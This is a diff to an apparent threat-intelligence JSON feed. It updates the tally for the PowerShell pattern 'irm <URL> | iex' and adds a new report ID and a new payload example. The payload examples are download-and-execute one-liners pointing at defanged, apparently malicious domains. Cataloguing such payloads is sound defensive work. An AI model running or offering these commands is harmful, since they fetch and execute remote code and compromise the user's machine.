@@ -93,10 +93,10 @@
   },
   {
     "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 8,
-    "ReportCount": 8,
+    "DistinctPayloadCount": 9,
+    "ReportCount": 9,
     "FirstSeen": "2026-12-02T16:02:11.534000+00:00",
-    "LastSeen": "2026-12-08T05:03:35.586000+00:00",
+    "LastSeen": "2026-12-08T17:53:51.402000+00:00",
     "ReportIds": [
       "cmx6bdjf70bi80omldzeyy6yo",
       "cmx6ue3na0dfo0omlxg47ig2w",
@@ -105,7 +105,8 @@
       "cmxdw26cr024o0omle0ubevga",
       "cmxdxp61p02qw0omlderbs297",
       "cmxdzkcs603gw0oml2h9msy1e",
-      "cmxe8hopo04l00omluekx9gpw"
+      "cmxe8hopo04l00omluekx9gpw",
+      "cmxf00957000e0omlyp4e670t"
     ],
     "PayloadExamples": [
       "irm 'https://cloudfire[.]cfd/CdnEyzQbCa30qj3J=fdf0550e63c5209a' | iex;",
@@ -115,6 +116,7 @@
       "irm 'https://fauilinga[.]icu/nMP04VDTKBsFu-7r=333c1f1e24381303' | iex;",
       "irm 'https://fauilinga[.]icu/z56eN_xVVfGrxdn6=35bfd803957cf1df' | iex;",
       "irm 'https://prediyama[.]icu/9WsjPPKO_ds5Gqay=83295f11e55738fb' | iex;",
+      "irm 'https://prediyama[.]icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4' | iex;",
       "irm 'https://prediyama[.]icu/JNqAqq-Zt8m1Raf3=30e24f3aae2b29a7' | iex;"
     ]
   },
